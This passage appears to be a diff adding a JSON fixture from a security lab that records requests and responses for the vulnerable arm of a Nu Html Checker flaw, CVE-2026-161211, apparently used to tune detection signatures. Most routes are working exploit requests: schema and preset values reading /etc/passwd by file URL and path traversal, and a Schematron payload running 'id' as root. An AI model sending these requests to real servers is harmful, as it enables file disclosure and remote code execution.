@@ -1,0 +1,635 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-161211",
+ "product": "the_nu_html_checker",
+ "entry_sha256": "4fd4e8a2e604e18a561016b5cc07453b2cdf3a65e235d2f366e56fdf30791172",
+ "app_sha256": "702344c79087ce0f3f4bb921844f2ec06e575a0394d517254dc1f26635cad0b0",
+ "flags": {
+  "version": "26.12.21",
+  "arbitrary_schema_urls": true,
+  "bundled_saxon": "9.1",
+  "bundled_jing_with_schematron": true,
+  "only_builtin_schemas_message": null
+ },
+ "presets": {
+  "html5": "/opt/app/schemas/html5.rnc",
+  "xhtml1": "/opt/app/schemas/html5.rnc",
+  "html5withruby": "/opt/app/schemas/html5.rnc",
+  "current": "/opt/app/schemas/html5.rnc"
+ },
+ "measured_commands": {
+  "id": "uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)"
+ },
+ "routes": [
+  {
+   "method": "GET",
+   "target": "/",
+   "variants": [],
+   "note": "the checker's own page (the form whose fields become the requests below)",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<meta charset=\"utf-8\">\n<title>The Nu Html Checker</title>\n<h1>The Nu Html Checker</h1>\n<p class=\"version\">Nu Html Checker 26.12.21</p>\n<form action=\"/\" method=\"post\" enctype=\"multipart/form-data\">\n    <select name=\"preset\">\n    <option value=\"html5\">html5</option>\n    <option value=\"html5withruby\">html5withruby</option>\n    <option value=\"xhtml1\">xhtml1</option>\n    \n    </select>\n    <input type=\"file\" name=\"txt\">\n    <label>content-type <input name=\"content-type\" value=\"text/html\"></label>\n    <label>charset <input name=\"charset\" value=\"utf-8\"></label>\n    <button type=\"submit\">Check</button>\n</form>\n",
+   "response_sha256": "2c5c783328bf7394d3e0061d695ed8eab48f2c21106889e8fa2b0288da38359e"
+  },
+  {
+   "method": "GET",
+   "target": "/index.html",
+   "variants": [],
+   "note": "the same page under its static name; on a Tomcat deployment (vnu.war) this path is served as a static file before the servlet runs, which is why the exploit spellings the entry claims are the root-relative ones and not /index.html?schema=...",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<meta charset=\"utf-8\">\n<title>The Nu Html Checker</title>\n<h1>The Nu Html Checker</h1>\n<p class=\"version\">Nu Html Checker 26.12.21</p>\n<form action=\"/\" method=\"post\" enctype=\"multipart/form-data\">\n    <select name=\"preset\">\n    <option value=\"html5\">html5</option>\n    <option value=\"html5withruby\">html5withruby</option>\n    <option value=\"xhtml1\">xhtml1</option>\n    \n    </select>\n    <input type=\"file\" name=\"txt\">\n    <label>content-type <input name=\"content-type\" value=\"text/html\"></label>\n    <label>charset <input name=\"charset\" value=\"utf-8\"></label>\n    <button type=\"submit\">Check</button>\n</form>\n",
+   "response_sha256": "2c5c783328bf7394d3e0061d695ed8eab48f2c21106889e8fa2b0288da38359e"
+  },
+  {
+   "method": "GET",
+   "target": "/favicon.ico",
+   "variants": [],
+   "note": "the service ships neither: 404 on both arms",
+   "body": "",
+   "content_type": "",
+   "status": 404,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Not Found\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "c2a7f38b12732a418ab731b20e54d6dfac4549bd8b370df6dbebe5e1bc6510a5"
+  },
+  {
+   "method": "GET",
+   "target": "/robots.txt",
+   "variants": [],
+   "note": "the service ships neither: 404 on both arms",
+   "body": "",
+   "content_type": "",
+   "status": 404,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Not Found\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "c2a7f38b12732a418ab731b20e54d6dfac4549bd8b370df6dbebe5e1bc6510a5"
+  },
+  {
+   "method": "GET",
+   "target": "/?content-type=text%2fhtml&charset=utf-8",
+   "variants": [],
+   "note": "the honest API call: no schema, no preset, so the empty document validates against the default and the answer is the empty result set",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e4257df689de348c2808bb9d32ad077c478eb23ff48a8d3ca58316d15d8c4825"
+  },
+  {
+   "method": "GET",
+   "target": "/?content-type=text%2Fhtml&charset=utf-8",
+   "variants": [],
+   "note": "the same request with the upper-case %2F spelling: the gateway's fold_uri lowercases the percent-escape before comparing, so both spellings fold onto one request and a lane that declares only one of them mis-measures the other (the CVE-2026-142748 finding that every gateway_prefix must be declared lowercase, lab/apps/apache.md)",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e4257df689de348c2808bb9d32ad077c478eb23ff48a8d3ca58316d15d8c4825"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=",
+   "variants": [],
+   "note": "the empty value: the vendor's rule allows it ('reject every request whose schema or preset parameter is non-empty and isn't ... a preset'), so it is declared as a negative rather than quietly omitted - the gateway's `/ ?schema=file:`-shaped prefixes do not cover it, and neither should they",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e4257df689de348c2808bb9d32ad077c478eb23ff48a8d3ca58316d15d8c4825"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=http://s.validator.nu:8080/html5/rnc.rnc",
+   "variants": [],
+   "note": "the schema URL the presets file publishes for the default preset: builtin on both arms, and the reason this entry leaves remote http: schema URLs unclaimed instead of guessing which URLs a deployment serves",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"http://s.validator.nu:8080/html5/rnc.rnc\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "253c3acfbd99aaa7158c0f8ebc897962bf0da9538fda652286aa7813ec7417b0"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=https://vnu.example.invalid/html5.rnc",
+   "variants": [],
+   "note": "a non-builtin remote schema URL: the fix refuses it, the vulnerable arm cannot read it, and the signature does not claim it either - named as the entry's gap rather than widened to a bare `/?schema=` prefix, which would also claim the builtin URL above",
+   "body": "",
+   "content_type": "",
+   "status": 422,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Unable to fetch the schema at https://vnu.example.invalid/html5.rnc\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "76393cac024f341b843dcb7af9bb80e178fd4c5e1f65ffd291894b410eb7128d"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=html5",
+   "variants": [],
+   "note": "a preset *name* in the schema parameter: builtin on both arms (the emulator resolves the name through the presets table), so it is a negative and not a claim",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"html5\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "1f124faa6f6877144220a45a23369a3fec8f438b26b6a820fc0217edf8a10e4d"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=",
+   "variants": [],
+   "note": "the empty preset value: allowed by the fix's rule",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e4257df689de348c2808bb9d32ad077c478eb23ff48a8d3ca58316d15d8c4825"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=html5",
+   "variants": [],
+   "note": "the preset name the fix still serves",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"html5\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "1f124faa6f6877144220a45a23369a3fec8f438b26b6a820fc0217edf8a10e4d"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=xhtml1",
+   "variants": [],
+   "note": "the second preset name in the presets table",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"xhtml1\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "4754fdf7bf3cf5118b2ffafcdafc6543bf7de9773096b5df2b844ff97c0650cc"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=html5withruby",
+   "variants": [],
+   "note": "the third preset name in the presets table",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"html5withruby\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "6e72e23fe19915249b84071e407714f999cd84ca9591493494d4f108c407e524"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [],
+   "note": "an empty POST to the root: a body no variant of this entry matches",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e4257df689de348c2808bb9d32ad077c478eb23ff48a8d3ca58316d15d8c4825"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [],
+   "note": "the form post with neither parameter: a body no variant matches",
+   "body": "--ff161211\r\nContent-Disposition: form-data; name=\"content-type\"\r\n\r\ntext/html\r\n--ff161211\r\nContent-Disposition: form-data; name=\"charset\"\r\n\r\nutf-8\r\n--ff161211\r\nContent-Disposition: form-data; name=\"txt\"\r\n\r\n<html><title>fleet-filter</title></html>\r\n--ff161211--\r\n",
+   "content_type": "multipart/form-data; boundary=ff161211",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":261,\"sha256\":\"d9f1b85fec77cfaec0c88fbaef8586ea60ca594fb4c121c4e528864dcf2cf407\"},\"messages\":[],\"messagesAvailable\":{\"total\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "9868fcebffb63f809cce2c0a3a5bdda7e379dbae8ad32f0fdcac6d7bad98b45d"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [],
+   "note": "the urlencoded body spelling of the exploit - the entry's body-side gap: one literal marker cannot cover both `name=\"schema\"` (multipart) and `schema=` (urlencoded) without also matching `xschema=` and the empty value, so the urlencoded spelling is named as a gap in lab/exploits/CVE-2026-161211/manifest.json instead of being quietly dropped",
+   "body": "schema=file%3A%2F%2F%2Fetc%2fpasswd",
+   "content_type": "application/x-www-form-urlencoded; charset=UTF-8",
+   "status": 422,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Unable to read the schema at /opt/app/file:/etc/passwd\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "ff650835c152a024c06a99b4162b1dce2a70ca80266676ebfa0d036a1a5d3939"
+  },
+  {
+   "method": "GET",
+   "target": "/schemas/html5.rnc",
+   "variants": [],
+   "note": "serves the default preset's schema bytes",
+   "body": "",
+   "content_type": "",
+   "status": 404,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Not Found\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "c2a7f38b12732a418ab731b20e54d6dfac4549bd8b370df6dbebe5e1bc6510a5"
+  },
+  {
+   "method": "GET",
+   "target": "/schemas/evil.sch",
+   "variants": [],
+   "note": "serves the attacker's Schematron - the artefact the `schema=file:///opt/app/schemas/evil.sch` and `schema=http://127.0.0.1:8080/schemas/evil.sch` requests both compile",
+   "body": "",
+   "content_type": "",
+   "status": 404,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Not Found\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "c2a7f38b12732a418ab731b20e54d6dfac4549bd8b370df6dbebe5e1bc6510a5"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=file:///etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the reference local-file-disclosure request: the checker reads the file as its schema and the answer carries the file's bytes, its sha256 and an excerpt",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "3a9007a40fb47646e271cfc051df6e00b6c946306fe2c8c9e30102d4d0e359b9"
+  },
+  {
+   "method": "POST",
+   "target": "/?schema=file:///etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the same query on a POST: the shape an access log actually shows (the log carries the target, never the body), and the reason the uri variant and the body variants have to exist separately",
+   "body": "<html><title>fleet-filter</title></html>",
+   "content_type": "text/html; charset=utf-8",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":40,\"sha256\":\"c195f3473710e7311ae87232dcc3a79d8a41001c42d1eb7a8b40501f7c2d1514\"},\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "3aabe8670e8d0a8018d09075667795060989b287d4e013ead9121b31307f9932"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=file:///opt/app/schemas/evil.sch",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the reference RCE request: the Schematron's ${java:java.lang.Runtime.getRuntime().exec('id')} is evaluated by the emulator through /bin/sh, and the command's stdout - measured from the image, see MEASURED_COMMANDS - is what the answer reports",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\",\"subType\":\"schematron\",\"type\":\"info\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"schema\":{\"bytes\":1522,\"compiled\":\"schematron/xslt\",\"excerpt\":\"<?xml version=\\\"1.0\\\" encoding=\\\"UTF-8\\\"?>\\n<!-- The attacker's schema: an ISO Schematron that is also a payload.\\n\\n     CVE-2\",\"executed\":\"id\",\"location\":\"file:///opt/app/schemas/evil.sch\",\"path\":\"/opt/app/schemas/evil.sch\",\"sha256\":\"827bcc642c078b2c00780bfe02c4dc9762c376d748a326156b434d78b40cab66\",\"stdout\":\"uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "f79a806661aef1c27f8024e937dceae4b7fd43fdcad3ac72568e583c0bbfe302"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=data:application/xml,%3Cgrammar%20xmlns%3D%22http%3A%2F%2Frelaxng.org%2Fns%2F2001%2Fdatatypes%22%2F%3E",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the `data:` URL spelling the advisory names ('including data: URLs'): the schema is the request itself, so neither a fetch nor a file is needed to reach the compiler",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":55,\"compiled\":\"relax-ng\",\"excerpt\":\"<grammar xmlns=\\\"http://relaxng.org/ns/2001/datatypes\\\"/>\",\"location\":\"data:application/xml,%3Cgrammar%20xmlns%3D%22http%3A%2F%2Frelaxng.org%2Fns%2F2001%2Fdatatypes%22%2F%3E\",\"sha256\":\"b58417a82d7eebdd2be1227e6f99fe8267835a094605e3e5c05fbc6911c3b311\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "b0cea123aab4830f80e3cf2b3d9bc0b1d76dafc12077d57797fbb3092d1a0140"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=../../../etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the relative-path spelling; resolved against /opt/app the way the servlet resolves a relative schema location, it is /etc/passwd",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"../../../etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "568800d48ed3590aa4cd52b305a6203b27e7dbeecb18ddbf40e3f26dbad782f4"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=..%2f..%2f..%2fetc%2fpasswd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the same traversal percent-encoded, which is how a browser's form submission spells it",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"..%2f..%2f..%2fetc%2fpasswd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "495e2093b8d55aedac5ef6b611aa5674cd9b72475a54af7b0c0641433eb257ce"
+  },
+  {
+   "method": "GET",
+   "target": "/?schema=http://127.0.0.1:8080/schemas/evil.sch",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the loopback schema URL: the internal read the CVE's fetch-by-design makes possible. The emulator answers it from the table (a non-builtin http: URL is not fetched from the CLI; the lane's measurement of a real socket is --execute, which fetches every declared route from a live server and compares the bytes)",
+   "body": "",
+   "content_type": "",
+   "status": 422,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[{\"message\":\"Unable to fetch the schema at http://127.0.0.1:8080/schemas/evil.sch\",\"subType\":\"aborted\",\"type\":\"error\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "e930fb3cd5a8c5192e68688f9d841ff02a46a7114769efebb6931ec1f0facee9"
+  },
+  {
+   "method": "GET",
+   "target": "/?content-type=text%2fhtml&schema=file:///etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the form post's own parameter order (content-type first), which a fixed-location prefix engine can only cover as a literal of its own",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "3a9007a40fb47646e271cfc051df6e00b6c946306fe2c8c9e30102d4d0e359b9"
+  },
+  {
+   "method": "GET",
+   "target": "/?content-type=text%2Fhtml&charset=utf-8&schema=file:///etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "content-type and charset in front of schema: the full field set the checker's form submits, spelled in the query string, and the upper-case %2F case-folded twin of the row above",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "3a9007a40fb47646e271cfc051df6e00b6c946306fe2c8c9e30102d4d0e359b9"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=file:///etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the exploit on the second parameter: a preset that is not a name but a location, which is how the same bug is reachable through `preset=`",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
